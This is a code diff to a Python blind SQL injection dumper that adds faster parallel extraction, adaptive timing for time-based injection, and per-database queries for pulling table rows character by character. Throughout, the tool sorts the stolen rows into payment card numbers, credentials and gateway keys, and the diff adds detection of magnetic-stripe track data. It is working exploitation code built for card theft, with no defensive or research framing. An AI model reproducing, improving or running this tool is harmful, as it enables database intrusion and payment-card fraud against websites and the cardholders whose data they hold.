@@ -32,6 +32,13 @@ from loguru import logger
 
 from sqli_scanner import SQLiResult, SQLiScanner
 
+# v5.0: Import card column scoring for priority table ordering
+try:
+    from auto_dumper import score_card_relevance, ALL_TRACK_PATTERNS, TRACK1_PATTERN, TRACK2_PATTERN
+except ImportError:
+    score_card_relevance = None
+    ALL_TRACK_PATTERNS = []
+
 
 # ====================== DATA CLASSES ======================
 
@@ -104,7 +111,10 @@ class BlindExtractor:
         self.max_string_len = max_string_len
         self.max_retries = max_retries
         self.stats = BlindExtractionStats(start_time=time.monotonic())
-        self._blind_concurrency = 5  # v3.6.6: Concurrent char extraction positions
+        self._blind_concurrency = 15  # v5.0: Increased from 5→15 for massive speedup
+        self._row_concurrency = 8    # v5.0: Parallel rows extracted simultaneously
+        self._col_concurrency = 6    # v5.0: Parallel columns per row
+        self._adaptive_time_threshold = None  # v5.0: Auto-calibrated time threshold
         
         # Parse URL & params
         self.base, self.params = scanner._parse_url(sqli.url)
@@ -208,8 +218,30 @@ class BlindExtractor:
         
         return true_diff < false_diff
 
+    async def _calibrate_time_threshold(self):
+        """v5.0: Measure baseline response time and set adaptive threshold.
+        
+        Instead of a fixed SLEEP(N) * 0.7 threshold, we measure the normal
+        response time and set threshold = baseline + (delay * 0.6).
+        This eliminates false positives from slow servers."""
+        if self._adaptive_time_threshold is not None:
+            return
+        
+        # Measure 3 normal responses to get baseline
+        times = []
+        for _ in range(3):
+            _, elapsed = await self._inject_raw(f"{self._prefix} AND 1=1{self._suffix}")
+            times.append(elapsed)
+        
+        baseline = sum(times) / len(times) if times else 0.5
+        self._adaptive_time_threshold = baseline + (self.time_delay * 0.6)
+        logger.debug(f"Adaptive time threshold: baseline={baseline:.2f}s, threshold={self._adaptive_time_threshold:.2f}s")
+
     async def _time_check(self, condition: str) -> bool:
-        """Time-based condition check — measure response delay."""
+        """Time-based condition check — measure response delay.
+        
+        v5.0: Uses adaptive threshold calibrated from baseline response time."""
+        await self._calibrate_time_threshold()
         dbms = self.sqli.dbms or "mysql"
         
         if dbms in ("mysql", ""):
@@ -237,7 +269,7 @@ class BlindExtractor:
         
         _, elapsed = await self._inject_raw(payload)
         
-        return elapsed >= (self.time_delay * 0.7)
+        return elapsed >= self._adaptive_time_threshold
 
     # ==================== STRING EXTRACTION ====================
 
@@ -542,6 +574,8 @@ class BlindDumper:
         self.max_columns = max_columns
         self.max_string_len = max_string_len
         self.timeout = timeout
+        self._row_concurrency = 8   # v5.0: Parallel rows per table
+        self._col_concurrency = 6   # v5.0: Parallel columns per row
         self._compiled_table_patterns = [re.compile(p, re.I) for p in self.TARGET_TABLE_PATTERNS]
         self._compiled_column_patterns = [re.compile(p, re.I) for p in self.TARGET_COLUMN_PATTERNS]
 
@@ -664,9 +698,10 @@ class BlindDumper:
                         f"  📥 Extracting {extract_count} rows × {len(target_cols)} cols from {table}"
                     )
                 
-                # Extract data
+                # Extract data  (v5.0: parallel rows+cols with progress)
                 rows = await self._extract_rows(
-                    extractor, sqli.dbms, db_name, table, target_cols, extract_count
+                    extractor, sqli.dbms, db_name, table, target_cols, extract_count,
+                    progress_callback=progress_callback,
                 )
                 
                 if rows:
@@ -885,52 +920,111 @@ class BlindDumper:
 
     # ==================== DATA EXTRACTION ====================
 
+    def _build_row_col_expr(self, dbms: str, table: str, col: str, row_idx: int) -> str:
+        """v5.0: Build the SQL expression to extract a single cell value."""
+        if dbms in ("mysql", "", "sqlite"):
+            return f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
+        elif dbms == "mssql":
+            return (
+                f"(SELECT TOP 1 CAST({col} AS VARCHAR(MAX)) FROM "
+                f"(SELECT {col}, ROW_NUMBER() OVER (ORDER BY (SELECT 1)) AS rn "
+                f"FROM {table}) AS T WHERE rn={row_idx+1})"
+            )
+        elif dbms == "postgresql":
+            return f"(SELECT {col}::text FROM {table} LIMIT 1 OFFSET {row_idx})"
+        elif dbms == "oracle":
+            return (
+                f"(SELECT {col} FROM (SELECT {col}, ROWNUM rn "
+                f"FROM {table}) WHERE rn={row_idx+1})"
+            )
+        else:
+            return f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
+
+    async def _extract_single_row(self, ext: BlindExtractor, dbms: str,
+                                   table: str, columns: List[str],
+                                   row_idx: int) -> Optional[Dict]:
+        """v5.0: Extract all columns for a single row IN PARALLEL."""
+        col_sem = asyncio.Semaphore(self._col_concurrency)
+        
+        async def extract_col(col: str) -> tuple:
+            async with col_sem:
+                expr = self._build_row_col_expr(dbms, table, col, row_idx)
+                value = await ext.extract_string(expr, max_len=self.max_string_len)
+                return col, value
+        
+        results = await asyncio.gather(*[extract_col(c) for c in columns])
+        
+        row = {}
+        empty = True
+        for col, value in results:
+            row[col] = value
+            if value:
+                empty = False
+        
+        return None if empty else row
+
     async def _extract_rows(self, ext: BlindExtractor, dbms: str, db_name: str,
                              table: str, columns: List[str],
-                             max_rows: int) -> List[Dict]:
-        """Extract rows from a table character by character."""
+                             max_rows: int,
+                             progress_callback: Callable[[str], Awaitable[None]] = None) -> List[Dict]:
+        """v5.0: Extract rows with PARALLEL row + column extraction.
+        
+        - Up to _row_concurrency rows extracted simultaneously
+        - Within each row, all columns extracted in parallel
+        - Progress reported every 10 rows
+        - Early termination on consecutive empty rows
+        """
+        row_sem = asyncio.Semaphore(self._row_concurrency)
+        results_by_idx = {}
+        empty_streak = 0
+        MAX_EMPTY_STREAK = 3  # Stop after 3 consecutive empty rows
+        
+        # Process rows in batches for proper early termination
+        batch_size = self._row_concurrency
         rows = []
         
-        for row_idx in range(max_rows):
-            row = {}
-            empty_row = True
+        for batch_start in range(0, max_rows, batch_size):
+            batch_end = min(batch_start + batch_size, max_rows)
             
-            for col in columns:
-                if dbms in ("mysql", "", "sqlite"):
-                    expr = f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
-                elif dbms == "mssql":
-                    # MSSQL: Use OFFSET/FETCH for newer versions, or ROW_NUMBER
-                    expr = (
-                        f"(SELECT TOP 1 CAST({col} AS VARCHAR(MAX)) FROM "
-                        f"(SELECT {col}, ROW_NUMBER() OVER (ORDER BY (SELECT 1)) AS rn "
-                        f"FROM {table}) AS T WHERE rn={row_idx+1})"
-                    )
-                elif dbms == "postgresql":
-                    expr = f"(SELECT {col}::text FROM {table} LIMIT 1 OFFSET {row_idx})"
-                elif dbms == "oracle":
-                    expr = (
-                        f"(SELECT {col} FROM (SELECT {col}, ROWNUM rn "
-                        f"FROM {table}) WHERE rn={row_idx+1})"
-                    )
+            async def extract_row_wrapper(idx: int) -> tuple:
+                async with row_sem:
+                    row = await self._extract_single_row(ext, dbms, table, columns, idx)
+                    return idx, row
+            
+            batch_results = await asyncio.gather(
+                *[extract_row_wrapper(i) for i in range(batch_start, batch_end)]
+            )
+            
+            # Process batch results in order
+            found_empty = False
+            for idx, row in sorted(batch_results, key=lambda x: x[0]):
+                if row is None:
+                    empty_streak += 1
+                    if empty_streak >= MAX_EMPTY_STREAK:
+                        found_empty = True
+                        break
                 else:
-                    expr = f"(SELECT {col} FROM {table} LIMIT {row_idx},1)"
-                
-                value = await ext.extract_string(expr, max_len=self.max_string_len)
-                row[col] = value
-                if value:
-                    empty_row = False
+                    empty_streak = 0
+                    rows.append(row)
             
-            if empty_row:
-                break  # No more data
+            if found_empty:
+                break
             
-            rows.append(row)
+            # Progress report every batch
+            if progress_callback and rows:
+                await progress_callback(
+                    f"    ⏳ {table}: {len(rows)} rows extracted ({ext.stats.requests_made} reqs)"
+                )
         
         return rows
 
     # ==================== DATA CATEGORIZATION ====================
 
     def _categorize_row(self, row: Dict[str, str], result: BlindDumpResult):
-        """Categorize extracted data into cards, credentials, and gateway keys."""
+        """Categorize extracted data into cards, credentials, and gateway keys.
+        
+        v5.0: Also detects Track1/Track2 magnetic stripe data.
+        """
         row_lower = {k.lower(): v for k, v in row.items()}
         
         # Check for card data patterns
@@ -948,8 +1042,17 @@ class BlindDumper:
                 card_entry["expiry"] = val
             elif any(k in col for k in ["holder", "cardholder", "name_on"]):
                 card_entry["cardholder"] = val
+            
+            # v5.0: Track data detection
+            if ALL_TRACK_PATTERNS:
+                for track_pat, track_type in ALL_TRACK_PATTERNS:
+                    if track_pat.search(val):
+                        card_entry["track_data"] = val
+                        card_entry["track_type"] = track_type
+                        logger.info(f"🔥 {track_type} data found in blind dump: {col}")
+                        break
         
-        if card_entry.get("card_number"):
+        if card_entry.get("card_number") or card_entry.get("track_data"):
             result.card_data.append(card_entry)
         
         # Check for credentials
